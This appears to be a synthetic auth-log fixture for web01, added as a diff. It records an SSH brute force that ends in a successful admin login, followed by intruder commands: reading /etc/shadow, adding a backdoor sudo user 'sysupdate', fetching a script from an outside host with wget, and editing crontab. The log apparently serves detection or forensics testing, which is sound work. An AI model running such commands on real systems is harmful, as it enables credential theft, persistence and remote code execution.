@@ -1,0 +1,27 @@
+Dec 27 08:01:12 web01 sshd[1021]: Accepted publickey for deploy from 192.0.2.10 port 51122 ssh2
+Dec 27 08:01:12 web01 sshd[1021]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Dec 27 08:15:40 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec 27 13:30:11 web01 sshd[2200]: Failed password for admin from 203.0.113.45 port 40000 ssh2
+Dec 27 13:30:14 web01 sshd[2201]: Failed password for root from 203.0.113.45 port 40001 ssh2
+Dec 27 13:30:16 web01 sshd[2202]: Invalid user test from 203.0.113.45 port 40002
+Dec 27 13:30:17 web01 sshd[2202]: Failed password for invalid user test from 203.0.113.45 port 40002 ssh2
+Dec 27 13:30:19 web01 sshd[2203]: Invalid user oracle from 203.0.113.45 port 40003
+Dec 27 13:30:20 web01 sshd[2203]: Failed password for invalid user oracle from 203.0.113.45 port 40003 ssh2
+Dec 27 13:30:23 web01 sshd[2204]: Failed password for admin from 203.0.113.45 port 40004 ssh2
+Dec 27 13:30:25 web01 sshd[2205]: Invalid user ubuntu from 203.0.113.45 port 40005
+Dec 27 13:30:26 web01 sshd[2205]: Failed password for invalid user ubuntu from 203.0.113.45 port 40005 ssh2
+Dec 27 13:30:29 web01 sshd[2206]: Failed password for root from 203.0.113.45 port 40006 ssh2
+Dec 27 13:30:32 web01 sshd[2207]: Failed password for admin from 203.0.113.45 port 40007 ssh2
+Dec 27 13:30:34 web01 sshd[2208]: Invalid user postgres from 203.0.113.45 port 40008
+Dec 27 13:30:35 web01 sshd[2208]: Failed password for invalid user postgres from 203.0.113.45 port 40008 ssh2
+Dec 27 13:30:38 web01 sshd[2209]: Failed password for admin from 203.0.113.45 port 40009 ssh2
+Dec 27 13:31:41 web01 sshd[2210]: Failed password for admin from 203.0.113.45 port 40010 ssh2
+Dec 27 13:31:44 web01 sshd[2211]: Failed password for admin from 203.0.113.45 port 40011 ssh2
+Dec 27 13:31:52 web01 sshd[2290]: Accepted password for admin from 203.0.113.45 port 40120 ssh2
+Dec 27 13:31:52 web01 sshd[2290]: pam_unix(sshd:session): session opened for user admin(uid=1002) by (uid=0)
+Dec 27 13:32:15 web01 sudo:    admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+Dec 27 13:33:40 web01 useradd[2301]: new user: name=sysupdate, UID=1003, GID=1003, home=/home/sysupdate, shell=/bin/bash
+Dec 27 13:33:52 web01 usermod[2305]: add 'sysupdate' to group 'sudo'
+Dec 27 13:35:07 web01 sudo:    admin : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.7/x.sh -O /tmp/x.sh
+Dec 27 13:36:20 web01 sudo:    admin : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/crontab -e
+Dec 27 14:02:44 web01 sshd[2290]: pam_unix(sshd:session): session closed for user admin
